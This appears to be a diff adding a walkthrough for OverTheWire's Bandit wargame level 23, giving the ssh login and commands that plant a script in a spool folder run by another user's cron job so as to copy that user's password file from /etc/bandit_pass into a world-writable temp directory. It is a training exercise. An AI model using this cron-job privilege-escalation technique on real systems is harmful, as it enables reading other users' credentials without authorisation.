@@ -1,0 +1,29 @@
+Bandit Level-23
+
+To connect to ssh run command:
+ssh -p 2220 bandit23@bandit.labs.overthewire.org
+
+Level(23-24) commands in sequence:
+Description of the problem -> A program is running automatically at regular intervals from cron, the time-based job scheduler. Look in /etc/cron.d/ for the configuration and see what command is being executed.
+
+Commands in sequence:
+1. cat /etc/cron.d/cronjob_bandit24
+
+2. cat /usr/bin/cronjob_bandit24.sh
+
+3. mkdir -p /tmp/mybandit24
+
+4. chmod 777 /tmp/mybandit24
+
+5. cat << 'EOF' > /tmp/mybandit24/getpass.sh
+   #!/bin/bash
+   cat /etc/bandit_pass/bandit24 > /tmp/mybandit24/pass.txt
+   EOF
+
+6. chmod 777 /tmp/mybandit24/getpass.sh
+
+7. cp /tmp/mybandit24/getpass.sh /var/spool/bandit24/foo/
+
+8. cat /tmp/mybandit24/pass.txt                                                  # Run this command after a minute.
+
+Use the password to enter level 24.
